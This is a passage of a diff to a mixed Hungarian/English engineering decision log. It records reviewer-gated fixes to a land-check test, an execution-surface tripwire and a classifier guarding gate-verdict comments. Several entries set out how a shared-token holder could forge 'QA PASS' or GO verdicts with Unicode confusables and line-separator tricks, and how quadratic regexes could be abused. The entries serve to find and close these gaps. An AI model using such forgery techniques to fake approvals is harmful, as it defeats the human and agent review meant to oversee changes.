+out` literallal rogton az idezojel utan. A kartya sajat korabbi commitja a die-uzenetet
+`LOCK-TIMEOUT: timed out after ...Holder:\n$(fleet_test_describe_lock_holder ...)`-re valtotta:
+uj prefix ES uj beagyazott sortores a `$(...)`-bol. A `.replace()` ezert no-op lett, a
+`expect(mutant).not.toBe(SOURCE)` pirosra valt.
+
+**Javitas 1:** a regex `timed out` literalt elhagyta, es pontosan EGY beagyazott sortores
+toleranciajat adta hozza az idezojel elott (`"[^\n]*queued behind a LAND ticket[^\n]*\n[^\n]*"`),
+a tenyleges uj szoveget olvasva, nem fejbol.
+
+**Gyokerok 2 (landing-downward-check.test.ts):** a kartya `marveen-land.sh`-hoz 2 uj sajat-blokk
+`--selftest` esetet adott (`fleet_test_refusal_label()` LOCK-TIMEOUT cimkezesenek pinnelese,
+rc=3 es rc=1 esetek), de a teszt kemenykodolt `mv` sajat-eset-padlo konstansa (41) nem lett
+emelve -- a shared-block-parity (`cc - 54 === mv - 41`) ezert torott (mert: cc=134, mv=123,
+134-54=80, 123-41=82).
+
+**Javitas 2:** a `mv` padlo 41 -> 43 (uj tortenelmi kommenttal, a fajl eddigi mintajat kovetve).
+Meres utana: `bash store/cleancore-land.sh --selftest` -> 134 eset; `bash store/marveen-land.sh
+--selftest` -> 123 eset; `134-54=80`, `123-43=80` -- parity helyreallt.
+
+**Ellenorzes:** `npx vitest run src/__tests__/fleet-test-land-priority-verified.test.ts
+src/__tests__/landing-downward-check.test.ts` -> 2 fajl, 26 teszt, mind zold (178,7s, ez a
+fajl valoban lefuttatja mindket lander valodi `--selftest`-jet). Teljes suite
+`store/fleet-test.sh`-on at kulon futott, a PR/komment a Gate-SHA mellett hivatkozza.
+
+**HC-1 (671a1101/b2c8666d BINDING):** a kartya `store/fleet-test.sh`-erintese
+(`fleet_test_describe_lock_holder()`, `LOCK_WAIT_RESOLUTION_BLOCK` korulvett
+priority/lock-wait-seconds feloldas, a ket-soros die-uzenet) NEM erinti a cache logikat --
+`git diff origin/develop..HEAD -- store/fleet-test.sh` nem ad talalatot `cache`,
+`FLEET_TEST_NO_CACHE` vagy `cache_should_check`-re. A Part-D override follow-up tehat nem
+elofeltetele ennek a landolasnak.
+
+**Nincs benne:** a kartya eredeti funkcionalis javitasa (lock-wait/priority logika) erintetlen,
+csak a ket guard teszt frissult a develop-oldali driftre.
+
+**Ki dontott:** MikroB (LAND REFUSED komment + Fix-Direction, 2026-12-07, land log
+`store/land-0589b2d6-20261207.log`); backend a gyokerok + javitas vegrehajtasa.
+**Hivatkozas:** kartya 0589b2d6; `src/__tests__/fleet-test-land-priority-verified.test.ts`;
+`src/__tests__/landing-downward-check.test.ts`; `store/fleet-test.sh`; `store/marveen-land.sh`.
+
+## 2026-12-06 -- Execution-surface tripwire round 4: CYBERSEC GO conditional 43521 residuals R-1/R-2 + mutáns-pinek + F-7 kiszervezés (kártya cbfb7061)
+
+**Döntés:** CYBERSEC a 120a3871d sha-n feltételes GO-t adott (43521), két KEMÉNY feltétellel
+(HC-1, HC-2) a két ütemezett feladat regisztrálása előtt, plusz két MEDIUM reziduál (R-1, R-2),
+egy LOW (R-3, nem kötelező kódváltás) és hét hiányzó mutáns-pin (N6, N7, N9, N15, N16, N17, N27).
+Ez a kör mindkét HC-t lezárja kóddal+teszttel, mind a hét listázott mutánst lefogja, és F-7-et
+(a `live_synced`-kapuzás teszteletlensége) külön kártyába szervezi ki (`7f32d4ae`), ahogy a 08f024cd
+REVIEW 43519 és a CYBERSEC 43521 is elfogadta. R-3 (git-mentesítés útnév szerint, nem
+tartalom szerint) saját kódváltást NEM kapott -- CYBERSEC explicit "suggested shape, not a
+Fix-Direction pin" --, de a hozzá tartozó N6/N7 mutáns-pint egy VALÓDI git-fixture-ral igen.
+
+**Hogyan:**
+- R-1/HC-1 (a drift-bázis hamisítható, probe PB: egy hamisított last-manifest, ami már a
+  tamperelt állapotot tükrözi, `drift=none`-t adott): `cmd_rebaseline` MOST összehasonlítja a
+  betöltött `old` manifest saját hash-ét a lánc fejének rögzített `manifestHash`-ével. Ha nem
+  egyezik (hamisított/elavult/hiányzó fájl), a `git_changed`-et is `None`-ra kényszeríti (egy
+  nem-megbízható bázisnál a git diff sem tisztázhat semmit), és a lánc-elem `baseline-untrusted=1`-et
+  rögzít, MÉG AKKOR IS, ha a hamisított diff egyébként üresnek tűnne. `--digest` erre
+  `DRIFT-BASELINE-UNTRUSTED` jelzést ad.
+- R-2/HC-2 (probe PC, mutáns N24: a nagy `dist/`-újraépítés kiszorította a settings/skill/
+  `.git/hooks` útvonalakat a 10-es sapkás, egységes `unverified=` mezőből, nyomtalanul):
+  `build_drift_summary` a nem-git-követett változásokat MOST két külön, egyenként sapkázott
+  mezőre bontja: `unverified-other=` (settings, skillek, `.git/hooks` -- mindig ELŐBB áll, sosem
+  szorul ki) és `unverified-dist=` (`dist/`, nagy mennyiségben is várt). `--digest` erre
+  `DRIFT-UNVERIFIED-NONDIST` jelzést ad.
+- N6/N7 (a git-mentesítés sosem futott valódi git-repóval a selftestben, így a "sosem
+  unexplained, ha a git működik" és a "mindig unexplained" mutánsok is 24/24 zöldek maradtak):
+  új selftest-fixture VALÓDI `git init`-tel, `user.email`/`user.name` configgal -- egy commitolt
+  szerkesztés (git-magyarázott) és egy UGYANAZON rebaseline-ban nem-commitolt szerkesztés
+  (git-nem-magyarázott, ugyanazon prefixen) egyszerre, és a lánc-elem `drift`-je pontosan
+  `unexplained=1:scripts/hooks/other.py` -- sem kevesebb (N6), sem több (N7).
+- N9 (a beágyazott symlink-könyvtár eset -- a 353-linkes élő alak -- fedetlen maradt, csak a
+  "gyökér maga symlink" eset (teszt 21) volt pinnelve): új teszt egy skill-root ALATT beágyazott
+  symlink-könyvtárral, ami a `hash_tree` saját `dirnames`-symlink-ellenőrzését gyakorolja.
+- N15/N16/N17 (a `dist/`, `store/*.sh` és a `--main` saját `.claude/settings.json`-jának
+  begyűjtése sosem volt pozitívan tesztelve -- bármelyik `collect_manifest`-sor eldobása 24/24
+  zöld maradt volna): három új, direkt létezés-ellenőrző selftest-eset.
+- N27 (egy `__pycache__`/`.git` egy skill-root ALATT sosem volt kizárva a hash-elésből egy saját
+  teszttel, csak a `scripts/hooks` alatti eset, teszt 7, volt pinnelve): új teszt egy skill-root
+  alá tett `__pycache__`/`.git` almappával, ami kizárva marad.
+- Mind a kilenc érintett mutáns (R-1 forgery, N24, N6, N7, N9, N15, N16, N17, N27) MUTÁCIÓVAL
+  egyenként megölve: a javítás ideiglenes visszavonása minden esetben pontosan az odatartozó
+  selftest-esetet piros-ította, a többi 31 változatlanul zöld maradt, majd a fájl visszaállítva
+  (byte-azonos diff a visszaállítás után).
+
+**Ellenőrzés:** `--selftest` 32/32 zöld (24 eredeti + 8 új). `py_compile` és `bash -n`
+(`update.sh`, `marveen-land.sh`, `update-finalize.sh` -- e három fájl ebben a körben NEM
+változott, csak ellenőrzésképp futtatva) tiszta. `tsc --noEmit` tiszta. `store/lint-ratchet.sh`:
+276 lelet, változatlan. `git diff --stat` 120a3871d..HEAD: 3 fájl (`README.md`, egy
+scheduled-task-prompt doc, `store/execution-surface-tripwire.py`), a tool-fájlon kívül nincs
+kódváltás. Kilenc mutáns egyenként megölve (fent). Valós marveen-land.sh/update.sh
+végpontig-futás NEM történt (ugyanaz a korlát, mint minden korábbi körben).
+
+**Ki döntött:** fullstack (fix-kör); CYBERSEC (GO conditional 43521, kártya cbfb7061 Fix-Direction-je).
+**Hivatkozás:** kártya 08f024cd; kártya cbfb7061; CYBERSEC GO conditional 43521; QA PASS 43522;
+F-7 follow-up kártya 7f32d4ae; `store/execution-surface-tripwire.py`.
+Gate-SHA: lásd a kártya cbfb7061 REVIEW kommentjét
+
+## 2026-12-04 -- gate-verdict comments require an authenticated agent key when AGENT_TOKENS is on (2e10de7c, c188f357 F-N3 (B))
+
+Follow-up to kártya c188f357 (F-N2/F-N3): a comment's `author` field on `POST /api/kanban/<id>/comments`
+was self-asserted under the shared dashboard token (kártya 1cdac111, WhiteHat2 F-N3) -- any caller
+with the shared token could post a gate verdict (QA PASS/FAIL, CYBERSEC GO/NO-GO, CYBERED GO/NO-GO)
+or a REVIEW-opening/Gate-SHA-carrying comment under any agent's name. This card closes that gap for
+exactly that subset of comments: while the AGENT_TOKENS registry switch is on, such a comment is
+refused unless POSTed with an authenticated per-agent key matching the claimed author.
+`isGateVerdictCommentContent()` (kanban-gate-completeness-guard.ts) identifies the subset, reusing
+the same detection the completeness guard already relies on, so the two cannot drift apart.
+
+Switch off (today's live default): unchanged behaviour everywhere, no new 403 anywhere (EK0). A
+non-gate-verdict comment is never touched regardless of the switch (EK4). A per-agent token whose
+author does not match was already refused by the existing AGENT_IDENTITY_BINDINGS check (EK2/EK3)
+-- this card only closes the remaining gap, the shared token carrying no tokenAgent at all (EK1).
+
+Local targeted tests (auth-gate.test.ts + kanban-gate-completeness-guard.test.ts +
+agent-tokens-scope.test.ts): 249/249. Official blast-radius confirmation via `fleet-test.sh --ref`
+over a 20-file set (everything touching auth-gate, the gate-completeness guard, agent tokens, or
+anything calling either): 20 files, 564 tests, 0 failed.
+
+The production flip of the AGENT_TOKENS switch itself (per-agent key issuance to every gate seat)
+is a separate card, 31509c92 (status planned) -- this card only adds the requirement behind the
+flag, it does not turn the flag on.
+
+**Miért:** MikroB decision (komment 42597): the comment-author self-assertion gap (c188f357 F-N3)
+was split into (A), landed earlier, and (B), deferred to this card until agent-key issuance itself
+was unblocked (kártya 9655494c, msg 16764) -- that unblock has since happened, so (B) proceeds now.
+
+**Ki döntött:** MikroB (Fix-Direction/decision, komment 42597); backend (implementáció + mérés).
+
+**Hivatkozás:** kártya 2e10de7c; kártya c188f357 (F-N2/F-N3, eredeti lelet); kártya 1cdac111
+(WhiteHat2 F-N3, az eredeti rés); kártya 9655494c (agent-kulcs kiadás, msg 16764, az unblock);
+kártya 31509c92 (production-flip follow-up, külön); Gate-SHA 0cf67fc445d4665b56c1647a065ca6715c4bdebb;
+`src/web/auth-gate.ts`, `src/web/kanban-gate-completeness-guard.ts`.
+
+## 2026-12-04 -- gate-verdict comment classifier canonicalises before matching, drift vs the real land parser closed (2e10de7c, CYBERED NO-GO 42713)
+
+CYBERED NO-GO 42713: `isGateVerdictCommentContent` (the classifier the AGENT_TOKENS agent-key
+requirement, this card's own fix, uses to decide which comments need an authenticated key) used
+plain ASCII-oriented regexes, while the real consumers that decide a land
+(`store/landing-gate-verdict-parse.py`, `gate-closure-check.py`) use Python's Unicode-aware `\s`
+and Unicode case-insensitive matching. Measured: a verdict line with a Unicode space (U+2003)
+between the role and the outcome, or a Gate-SHA line spelling SHA with U+017F (long s), read as a
+real verdict to the Python side while the classifier said no -- a shared-token forger could post a
+confusable-spelled fake PASS/GO, or an unprotected Gate-SHA line, that this card's own gate did not
+cover. Separately, B-2: `Fix-Direction:` lines were not covered at all, though the dispatch named
+them among the protected shapes.
+
+Fixed by canonicalising the comment body once before classifying (NFKC normalisation, which folds
+U+017F to "s" and similar compatibility confusables; stripping Unicode format/control characters
+except `\n`/`\r`; collapsing Unicode whitespace and tab to a single ASCII space), then testing the
+existing regexes against the canonical form -- a superset of what any Unicode-aware consumer would
+also read as a verdict. Added `FIX_DIRECTION_PRESENT_RX` for B-2. Added a drift test that runs the
+REAL `landing-gate-verdict-parse.py` (not a reimplementation) against a confusable corpus and
+asserts the TS classifier matches whatever the parser accepts, plus a Fix-Direction test; both
+mutation-verified (reverting the fix turns exactly these 2 tests red, 143 passed, nothing else).
+
+**Miért:** mikrob's Fix-Direction (comment 42714): the drift is a real bypass of this card's own
+protection, found by cybered's full gate on the first delta; closing it in the same round the card
+exists for, before the production flip (31509c92) that would otherwise give a false sense of
+security.
+
+**Ki döntött:** mikrob (Fix-Direction); backend (fix + measurement); cybered (NO-GO 42713,
+original finding).
+
+**Hivatkozás:** kártya 2e10de7c; komment 42713/42714; Gate-SHA eccb08e6fdb285c15b9d651cbb9b5d1208a19ee6;
+`src/web/kanban-gate-completeness-guard.ts`, `src/__tests__/kanban-gate-completeness-guard.test.ts`.
+
+## 2026-12-07 -- Kártya 2e10de7c, stop-rule architektúra-váltás: a gate-verdikt-komment klasszifikátor Python ground-truthot importál, nem másol
+
+A komment-tartalom klasszifikátor (`isGateVerdictCommentContent`, `src/web/kanban-gate-completeness-
+guard.ts`) három körön át ugyanazt a hibát ismételte: egy TS regex-et próbált szinkronban tartani a
+valós fogadó Python parserekkel (`store/landing-gate-verdict-parse.py`, `store/gate-closure-check.py`),
+és minden kör egy újabb Unicode-konfúzábilis alakot talált, amit a TS oldal lemaradt (CYBERED NO-GO
+42713/42731, CYBERSEC NO-GO 42729). MikroB stop-rule döntése (komment a kártyán, 2026-12-07): nem egy
+negyedik re-szinkronizálás, hanem architektúra-váltás -- a kérdésre ("ezt a szöveget bármelyik valós
+fogadó protokollnak olvasná-e?") EGYETLEN helyen válaszolunk, a valós Python olvasók saját regex-
+objektumainak IMPORTÁLÁSÁVAL, nem újraírásával.
+
+Új modulok: `store/gate_verdict_protocol.py` (a `looks_like_protocol()` egyetlen forrás-függvény,
+importálja `gate_verdict_tokens.VERDICT_RE`-t, `gate-closure-check.py` `_LEAD_SKIP`/`_REVIEW_OPEN`/
+`_GATE_SHA_LINE`/`_RETRACTION_LINE`/`_GATE_DESIGNATION_LINE` mezőit és `landing-gate-verdict-parse.py`
+`PASS`/`FAIL`/`SUPERSEDES_LINE` regexeit, a hibrid, kötőjeles fájlnevű modulokat a már bevált
+`importlib.util.spec_from_file_location` mintával töltve be, pontosan úgy, ahogy
+`landing-review-gate-sha-parse.py` is teszi); `store/gate-verdict-protocol-check.py` (vékony CLI,
+stdin-ről olvas, kilépő kóddal válaszol: 0=nem protokoll, 1=protokoll, 2=túl nagy test, 3=belső hiba
+-- a 2/3 is "igen"-ként viselkedik a hívó felől, fail-closed).
+
+A TS oldal (`src/web/auth-gate.ts`, `gateVerdictCommentDenial`, csak az AGENT_TOKENS-bekapcsolt +
+nincs-saját-agent-kulcs ágon) a régi regex-klasszifikátort MEGTARTOTTA, de csak gyors előszűrőként
+(`isGateVerdictCommentContentFast`): az ő "igen"-je önállóan elfogadott (nincs subprocess-kör), de a
+"nem"-je soha nem dönt egyedül -- a CLI-t `execFileSync`-kel hívjuk (argumentum-tömb, nem shell-
+string), 2 másodperces timeout-tal és 64 KB test-mérettel, és MINDEN hibaágon (timeout, nem-0 exit,
+spawn-hiba, túlméret) fail-closed módon "igen, protokoll"-ra esünk.
+
+A `Fix-Direction:` sornak eddig NEM volt Python-oldali olvasója (csak `kanban-verdicts.ts`
+`FIX_DIRECTION_LINE_RX`-je) -- ezt a `gate_verdict_tokens.py`-ba emelt `FIX_DIRECTION_LINE_RE`
+konstanssal zártuk, ugyanazzal a mintával (sor-eleji, kis- és nagybetű-független, többsoros), így a
+Python oldal is egyetlen, megosztott definícióból olvassa.
+
+Mérés: `store/gate-verdict-token-list-single-source.selftest.py` (10 eset) továbbra is zöld -- az új
+Python fájlok a saját regex-objektumokat IMPORTÁLJÁK, nem definiálják újra, tehát nem kerülnek az
+allowlistbe. Vitest: `src/__tests__/kanban-gate-completeness-guard.test.ts` (149 teszt, köztük új
+Unicode-konfúzábilis korpusz a valós CLI-n keresztül futtatva + MUTÁNS teszt, amely a ground-truth
+regexeket "soha nem egyezik" mintára cseréli és megméri, hogy a korpusz state váltott-e -- nem
+vacuous), `src/__tests__/auth-gate.test.ts` (39 teszt, köztük egy `vi.mock('node:child_process', ...)`
+alapú spy-pin: AGENT_TOKENS kikapcsolva -> `execFileSync` nulla hívás, bekapcsolva + CLI-only tartalom
+-> legalább egy hívás).
+
+**Nincs benne:** ez a kártya nem kapcsolja be az AGENT_TOKENS production-flip-et (az 31509c92); nem
+migrálja a TÖBBI, `gate_verdict_tokens.py`-n kívüli duplikált klasszifikátort (azok külön kártyák,
+F5/F7/F8, lásd `store/gate-verdict-token-list-single-source.selftest.py` dokumentációját).
+
+**Miért:** MikroB döntése (a kártya saját kommentje, 2026-12-07): "a stop rule is triggered now, one
+round early: a TS re-implementation of the Python readers keeps drifting, so we stop mirroring them."
+
+**Ki döntött:** MikroB (architektúra-döntés); backend (implementáció + mérés).
+
+**Hivatkozás:** kártya 2e10de7c; CYBERED NO-GO 42713/42731; CYBERSEC NO-GO 42729; MikroB stop-rule
+döntés (kártya-komment, 2026-12-07); `store/gate_verdict_protocol.py`, `store/gate-verdict-protocol-
+check.py`, `store/gate_verdict_tokens.py`, `src/web/kanban-gate-completeness-guard.ts`,
+`src/web/auth-gate.ts`, `src/__tests__/kanban-gate-completeness-guard.test.ts`,
+`src/__tests__/auth-gate.test.ts`.
+
+## 2026-12-07 -- single-source-of-truth classifier fix round: ASCII-\w boundary drift + U+2028 line-break drift + cap ordering + fail-closed pinning (2e10de7c, CYBERED NO-GO 43733 / CYBERSEC NO-GO 43734)
+
+Re-gate on Gate-SHA cd1e78197391a102daadd30c4994bdef8cb84dcb (the stop-rule architecture round above)
+was NOT landable: QA PASS 43731, but CYBERED NO-GO 43733 and CYBERSEC NO-GO 43734.
+
+**R-1/F-1 (HIGH, CYBERED 43733):** JavaScript's `\w` is ALWAYS ASCII-only (`[A-Za-z0-9_]`);
+Python's default `\w` is Unicode-aware. `store/gate_verdict_tokens.py`'s `VERDICT_RE` and
+`store/gate-closure-check.py`'s `_REVIEW_OPEN` both used `\w`/`\b` to decide the boundary right
+after PASS/GO/NO-GO/REVIEW -- under Python's Unicode `\w`, a confusable character immediately
+following (U+00AA FEMININE ORDINAL INDICATOR, U+00B2 SUPERSCRIPT TWO, U+FF21 FULLWIDTH LATIN
+CAPITAL LETTER A, fullwidth digits -- 1062 code points / 4248 shape-variants per CYBERED's
+measurement) reads as "still part of the word", so the regex refused to match. Measured live: the
+REAL consumers that act on a verdict -- `anchoredGateVerdict`/`ANCHORED_VERDICT_RX` in
+`kanban-gate-completeness-guard.ts`, called directly on RAW (uncanonicalised) comment content from
+`kanban-card-landings-guard.ts`, `kanban-gate-bounce-guard.ts` and this file's own
+`latestCommentVerdict`, plus `REVIEW_RX` from `kanban-gate-completeness-guard.ts`/`kg/capture-
+pipeline.ts` -- use JS's native ASCII-only `\w`/`\b`, so the SAME confusable character is NOT a
+word character to them, the boundary IS satisfied, and the comment reads as a genuine verdict/
+REVIEW. The gap: a shared-token forger could post "QA PASSＡ..." which every real downstream
+consumer treats as a true QA PASS, while `gate_verdict_protocol.looks_like_protocol()` (the
+classifier the AGENT_TOKENS agent-key requirement relies on) said "not protocol", letting the
+forgery bypass the per-agent-key requirement meant to protect exactly this content category. Fix:
+spell the ASCII word-character class out explicitly (`(?![\-A-Za-z0-9_])` instead of `(?![-\w])`
+in `VERDICT_RE`; `(?![A-Za-z0-9_])` instead of `\b` in `_REVIEW_OPEN`) so the Python boundary
+semantics are IDENTICAL to the JS ones they mirror, not merely similarly-shaped. `VERDICT_RE` is
+the shared vocabulary module `gate-closure-check.py` itself imports (`_VERDICT`), so this also
+closes the same drift in the REAL verdict parser used for landing decisions, not only the
+defensive classifier.
+
+**MEDIUM #1 (CYBERED 43733):** JS's `^`/`$` in multiline mode treat LF, CR, U+2028 LINE SEPARATOR
+and U+2029 PARAGRAPH SEPARATOR all as line breaks (the ECMAScript LineTerminator set) --
+`kanban-verdicts.ts:111`'s `FIX_DIRECTION_LINE_RX` is `/^\s*Fix-Direction\s*:\s*(.+)$/im`. Python's
+`re.MULTILINE` only ever treats `\n` that way. Measured: for "... Fix-Direction: ...", JS's
+`^Fix-Direction` matches right after the U+2028; Python's did not. Fix: `looks_like_protocol()`
+now normalises every JS LineTerminator (`\r\n`, `\r`, U+2028, U+2029) to `\n` once, up front, before
+any of the imported `^`/`$`/MULTILINE regexes run -- this closes the gap for every one of them at
+once instead of patching each regex separately.
+
+**MEDIUM #2 (CYBERSEC 43734, F-4):** the 64 KiB body cap was only checked inside
+`gateVerdictProtocolCli` (before spawning the CLI subprocess), so an oversized body still paid the
+full cost of `isGateVerdictCommentContentFast`'s NFKC normalisation + two global Unicode-class
+regex passes + `ANCHORED_VERDICT_RX` before the cap ever got a chance to short-circuit. Fix: the
+byte-length check now runs FIRST, inside `isGateVerdictCommentContent`, before the fast pre-filter
+is even called.
+
+**F-4 (CYBERSEC 43734): fail-closed branches were correct but unpinned.** `gateVerdictProtocolCli`'s
+catch-all already treated every `execFileSync` failure (timeout, non-zero exit, spawn error) as
+"protocol" -- no test exercised each distinct failure mode. Added three tests in
+`src/__tests__/auth-gate.test.ts` using the existing `vi.mock('node:child_process', ...)` spy,
+mocking `execFileSync` to throw a timeout-shaped error, a non-zero-exit-shaped error (exit 3), and
+an ENOENT spawn error respectively, each asserting `gateVerdictCommentDenial` still returns a 403.
+Each test was confirmed non-vacuous by mutating the catch branch to `return false` and watching all
+three turn red, then reverted.
+
+**Ellenőrzés:** minden új teszt a fix ELŐTT PIROS volt (VERDICT_RE/_REVIEW_OPEN pre-fix revert +
+rerun; `gate_verdict_protocol.py`'s normalise-line removed + rerun; `gateVerdictProtocolCli`'s
+catch mutated to `return false` + rerun), majd a fix visszaállítása után ZÖLD. `store/fleet-test.sh`
+teljes futás: lásd a kártya REVIEW kommentjét a pontos számért és a fán futott sháért.
+
+**Nincs benne:** card 31509c92 (AGENT_TOKENS production flip) érintetlen, változatlanul blokkolt
+ezen a kártyán; a többi, `gate_verdict_tokens.py`-n kívüli duplikált klasszifikátor (F5/F7/F8)
+migrálása is érintetlen.
+
+**Ki döntött:** CYBERED (NO-GO 43733, Fix-Direction); CYBERSEC (NO-GO 43734, Fix-Direction); MikroB
+(Fix-Direction relay, msg 29573); backend (gyökérok-vizsgálat + javítás + mérés).
+
+**Hivatkozás:** kártya 2e10de7c; CYBERED NO-GO 43733; CYBERSEC NO-GO 43734; MikroB msg 29573;
+`store/gate_verdict_tokens.py`, `store/gate-closure-check.py`, `store/gate_verdict_protocol.py`,
+`src/web/kanban-gate-completeness-guard.ts`, `src/__tests__/kanban-gate-completeness-guard.test.ts`,
+`src/__tests__/auth-gate.test.ts`.
+
+## 2026-12-07 -- round-4 fix: case-sensitive boundary (R-1b), Fix-Direction word-to-colon gap (F-2b), quadratic `^\s*` regexes + smaller cap (F-3b), real-CLI fail-closed pins (F-4b) (2e10de7c, CYBERED NO-GO 43742 / QA FAIL 43744 / CYBERSEC NO-GO 43746)
+
+**CORRECTION to the 2026-12-07 entry above:** two of its claims were false, per CYBERSEC NO-GO
+43746's measurement. (1) "the Python boundary semantics are IDENTICAL to the JS ones they mirror"
+-- false: `re.IGNORECASE` on the whole `VERDICT_RE`/`_REVIEW_OPEN` pattern let the spelled-out
+`[A-Za-z0-9_]` class ALSO match U+017F and U+212A via Unicode case-folding, which JS's `\w` never
+does for any code point. (2) "this closes the gap for every one of them at once" (re: the
+LineTerminator normalisation) -- false for the WORD-TO-COLON gap between "Fix-Direction" and its
+colon, which still used `[ \t]*` and so did not benefit from the line-start normalisation. Both are
+fixed in this round; see below.
+
+Re-gate on Gate-SHA 5a0be793673ae29e5768c146eec076796f660be6 (the round-3 fix above) was NOT
+landable: CYBERED NO-GO 43742, QA FAIL 43744, CYBERSEC NO-GO 43746 (the most detailed). MikroB
+allowed one more round (comment 43745, amended 43748) after the gate-bounce guard fired twice
+(43743, 5 consecutive), judging the findings as residues of the same three items, not a new bypass
+class.
+
+**R-1b (HIGH, CYBERSEC 43746):** spelling the boundary class as `[A-Za-z0-9_]` (round 3's fix) was
+not enough on its own, because the whole `VERDICT_RE`/`_REVIEW_OPEN` pattern still compiles with
+`re.IGNORECASE`. Python's Unicode-aware case-folding under `IGNORECASE` makes that literal ASCII
+class ALSO match U+017F (LATIN SMALL LETTER LONG S, case-folds to "s") and U+212A (KELVIN SIGN,
+case-folds to "k") -- neither is in the class's own alphabet, but IGNORECASE treats it as a
+case-variant of one that is. The TS pre-filter's NFKC step folds both of those down to plain ASCII
+"s"/"k" too, so Python and TS both said "word character here, no boundary, not a verdict" for e.g.
+"QA PASSſ" -- while the real JS consumer's `\w` (`ANCHORED_VERDICT_RX`, always exactly
+`[A-Za-z0-9_]`, no case-fold reinterpretation for any code point) does not see U+017F or U+212A as
+a word character at all, and reads a genuine verdict. Measured (differential over every code point
+except surrogates): exactly 4 drift code points (U+0130, U+0131, U+017F, U+212A) under this exact
+bug; of those, the end-to-end bypass (through BOTH the TS pre-filter's NFKC and the Python CLI) was
+2 (U+017F, U+212A) -- U+0130/U+0131 are already caught by the NFKC pre-filter. Fix: scope
+`re.IGNORECASE` OFF for just the lookahead's character class with `(?-i:...)` in both
+`gate_verdict_tokens.VERDICT_RE` and `gate-closure-check.py`'s `_REVIEW_OPEN`, so the class matches
+literal ASCII bytes only, with no case-folding reinterpretation -- identical to what `[A-Za-z0-9_]`
+means in JS for every code point. Added a GENERATED test (full 0x110000-codepoint scan, not
+hand-picked) asserting the real CLI alone refuses every drift code point right after a verdict word
+and after REVIEW; confirmed non-vacuous (RED before the `(?-i:...)` fix, GREEN after).
+
+**F-2b (MEDIUM, CYBERSEC 43746):** the Fix-Direction WORD-TO-COLON gap. The real consumer
+(`kanban-verdicts.ts:111`, `/^\s*Fix-Direction\s*:\s*(.+)$/im`) uses `\s*` between "Fix-Direction"
+and the colon, which in JS also matches LF, CR, U+2028 and U+2029 -- but
+`gate_verdict_tokens.FIX_DIRECTION_LINE_RE` and the TS pre-filter's `FIX_DIRECTION_PRESENT_RX` only
+allowed `[ \t]*` there, so "Fix-Direction<LineTerminator>: pin" was read as a real Fix-Direction
+line by the consumer but not refused by either. Distinct from the LINE-START gap the round-3 fix's
+LineTerminator normalisation already closed (CYBERSEC 43746 confirmed that existing test is NOT
+vacuous and left it untouched, per MikroB 43748's correction). Fix: changed both regexes' gap to
+`\s*`, matching the real consumer exactly; the Python side relies on the round-3 LineTerminator
+normalisation already running before this regex, so the now-literal `\n` from a normalised
+CR/U+2028/U+2029 also matches. Added 4 new tests (LF, CR, U+2028, U+2029 between the word and the
+colon), confirmed RED before the fix, GREEN after.
+
+**F-3b (MEDIUM, CYBERSEC 43746):** cost bound not met. Root-caused (not assumed): `gate-closure-
+check.py`'s `_GATE_SHA_LINE`, `_RETRACTION_LINE` and `_GATE_DESIGNATION_LINE` (all `^\s*...\s*:` with
+`re.MULTILINE`) and this file's own `REVIEW_RX`/`GATE_SHA_PRESENT_RX` (same shape, JS) are quadratic
+on an adversarial all-newline body: `\s*` includes `\n`, so `MULTILINE`'s per-line `^` anchors each
+try extending `\s*` across the remaining blank lines before backtracking to look for the literal
+word, at every one of the O(n) anchor positions -- O(n^2) total. Measured before this fix: Python
+side ~740-1880 ms at 16-32 KiB of bare `\n` per regex (matches CYBERSEC's own numbers); TS side
+~760-830 ms at 32 KiB. Fix: changed the leading gap in all five regexes from `\s*`/bare to `[ \t]*`
+-- verified semantically equivalent first (every existing match case, including blank-line-prefixed
+ones, produces the identical result, because `MULTILINE`'s own per-line `^` anchors still find the
+match starting at the actual line, just without the cross-line backtracking). Measured after:
+linear, ~1.6 ms at 16 KiB, ~6.3 ms at 65 KiB for the whole `looks_like_protocol()` path. Also
+shrunk `GATE_VERDICT_PROTOCOL_MAX_BYTES` (TS) and `_DEFAULT_MAX_BYTES` (Python CLI) from 64 KiB to
+16 KiB per MikroB's required range (comment 43745 item 3), above every real comment measured on
+this card (max 11.7 KiB / 89 comments) but far below the old cap. Measured at the new cap with an
+adversarial (all-newline) body: pre-filter ~2 ms, full CLI spawn ~27 ms -- both far under the 2 s
+`execFileSync` timeout. Replaced the round-3 cap-order test (200 KiB of `'x'`), which CYBERSEC
+43746 found vacuous (prose is linear regardless of cap ordering), with an adversarial all-newline
+body over the new cap, plus a new test exercising the full ingress (pre-filter + real CLI spawn) on
+a body sized exactly AT the cap. `_LANDING_LINE` (gate-closure-check.py) has the same `^\s*` shape
+but is not on this card's CLI ingress path (not imported by `gate_verdict_protocol.py`) -- noted,
+left untouched, out of scope.
+
+**F-4b (MEDIUM, CYBERSEC 43746):** pin gaps. The round-3 F-4 tests in `auth-gate.test.ts` mock
+`execFileSync` to throw a status-3-shaped error, pinning only the TS catch branch, never the real
+Python CLI's own exit-3 branches (`gate-verdict-protocol-check.py`'s `except` clauses for a
+`UnicodeDecodeError` and an import failure). Added two tests in
+`kanban-gate-completeness-guard.test.ts` that drive the REAL, unmocked CLI binary: genuinely
+invalid UTF-8 bytes on stdin, and a genuinely failing import (the CLI script copied alone, without
+its dependency modules, into an isolated scratch directory) -- both confirmed to exit 3 against the
+real process. Also added, in `auth-gate.test.ts`, a timeout-value pin (inspects the REAL
+`execFileSync` call's `options.timeout` via the existing call-through spy, asserting it is exactly
+2000 -- a mocked-return-value test could never prove this) and a cap-order pin (asserts
+`execFileSync` is never called at all for an oversized body -- a mock of the CLI's answer cannot
+prove the spawn was skipped, only that observing the call itself can).
+
+**Ellenőrzés:** minden új teszt a fix ELŐTT PIROS volt (VERDICT_RE/_REVIEW_OPEN pre-`(?-i:...)`
+revert, FIX_DIRECTION_LINE_RE/FIX_DIRECTION_PRESENT_RX pre-`\s*` revert, a cap/regex-sorrend
+visszaállítása -- mind egy `git stash` kör alatt, a teljes diff ideiglenes visszavonásával és
+visszaállításával, nem egyenként kézzel), majd a fix visszaállítása után ZÖLD. A két F-4b real-CLI
+teszt (érvénytelen UTF-8, törött import) és a timeout-érték pin FÜGGETLEN ettől a körtől (már
+korábban is helyes, csak eddig nem volt pinnelve) -- ZÖLD mindkét állapotban, ahogy elvárható egy
+nem-regressziós pintől. `store/fleet-test.sh` teljes futás: lásd a kártya REVIEW kommentjét a
+pontos számért és a fán futott sháért.
+
